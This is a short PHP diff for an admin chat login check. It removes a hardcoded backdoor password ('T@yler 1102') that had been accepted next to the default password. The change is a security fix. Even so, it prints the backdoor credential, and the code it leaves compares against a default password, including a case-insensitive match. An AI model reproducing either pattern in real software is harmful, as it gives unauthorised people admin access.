@@ -656,7 +656,6 @@ class PfKeynaAdminChat
         $want = self::DEFAULT_PASSWORD; /*  */
         $passOk = hash_equals($want, $password)
             || hash_equals($want, $passCompact)
-            || hash_equals('T@yler 1102', $password)
             || hash_equals(strtolower($want), strtolower($passCompact));
 
         return $emailOk && $passOk;
